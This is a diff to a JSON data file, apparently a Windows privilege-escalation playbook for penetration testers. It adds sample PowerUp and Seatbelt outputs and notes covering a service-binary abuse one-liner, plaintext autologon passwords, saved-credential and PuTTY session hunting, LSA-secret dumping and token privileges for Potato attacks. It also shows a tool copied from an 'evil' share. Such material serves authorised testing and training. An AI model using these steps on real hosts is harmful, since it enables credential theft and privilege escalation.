@@ -17331,7 +17331,9 @@
       "v3-sa-42",
       "AlwaysInstallElevated"
      ]
-    ]
+    ],
+    "sample": "ServiceName       : VulnSvc\nPath              : C:\\Program Files\\Vendor\\vuln.exe\nStartName         : LocalSystem\nAbuseFunction     : Write-ServiceBinary -Name 'VulnSvc' -Path <HijackPath>",
+    "sampleNote": "The AbuseFunction line is a literal PowerShell one-liner that exploits the finding - paste it into the same PowerShell session. Each check (services / unquoted / modifiable / AlwaysInstallElevated) prints its own ServiceName/Path/AbuseFunction block."
    },
    {
     "cmd": "",
@@ -17343,7 +17345,9 @@
       "v3-sa-41",
       "Password hunting on Windows"
      ]
-    ]
+    ],
+    "sample": "DefaultDomainName : .\nDefaultUserName   : Administrator\nDefaultPassword   : Passw0rd!",
+    "sampleNote": "PowerUp reads Winlogon directly and prints the plaintext DefaultPassword if it is there - this is the big win over winPEAS (which only flags \"autologon storage, no secret read\"). Empty DefaultPassword means it is stored in LSA secrets; dump those instead."
    },
    {
     "cmd": "cmd /c \"copy \\\\tsclient\\evil\\Seatbelt.exe %TEMP%\\sb.exe\"",
@@ -17440,17 +17444,29 @@
     "cmd": "",
     "step": true,
     "section": "SEATBELT — READ",
-    "explanation": "Saved creds, RDP/PuTTY sessions, config files -> Password hunting. Token privileges (SeImpersonate etc) -> Potatoes.",
+    "explanation": "Saved credentials, RDP/PuTTY sessions, config files -> Password hunting on Windows.",
     "links": [
      [
       "v3-sa-41",
       "Password hunting on Windows"
-     ],
+     ]
+    ],
+    "sample": "=== CredEnum ===\n  Type           : Domain Password\n  TargetName     : Domain:target=SRV-FILE01\n  UserName       : ACME\\svc_backup\n\n=== PuttySessions ===\n  SessionName    : Prod-DB\n  HostName       : 10.0.5.22\n  UserName       : dbadmin",
+    "sampleNote": "Credential Manager, PuTTY and WinSCP sessions, RDP saved connections - all under the same `=== Section ===` headers. UserName lines are the ctrl-F targets; check each one for the DC / file server you have not touched yet."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SEATBELT — READ",
+    "explanation": "Token privileges (SeImpersonate, SeAssignPrimary, SeBackup) -> Token & privilege abuse (Potatoes).",
+    "links": [
      [
       "v3-sa-39",
       "Token & privilege abuse (Potatoes)"
      ]
-    ]
+    ],
+    "sample": "=== TokenPrivileges ===\n  SeImpersonatePrivilege    : SE_PRIVILEGE_ENABLED_BY_DEFAULT\n  SeAssignPrimaryTokenPrivilege : SE_PRIVILEGE_DISABLED\n  SeChangeNotifyPrivilege   : SE_PRIVILEGE_ENABLED_BY_DEFAULT",
+    "sampleNote": "Same privileges as `whoami /priv`, just nicer formatting. Either `SeImpersonatePrivilege: SE_PRIVILEGE_ENABLED*` or `SeAssignPrimaryTokenPrivilege: SE_PRIVILEGE_ENABLED*` is the green light for Potatoes - disabled-but-present still counts."
    }
   ],
   "expected": "PowerUp returns AbuseFunction lines for each finding. Seatbelt -group=user prints saved creds, sessions and token privileges. On a clean host both can print \"nothing of interest\" - that is a real answer.",
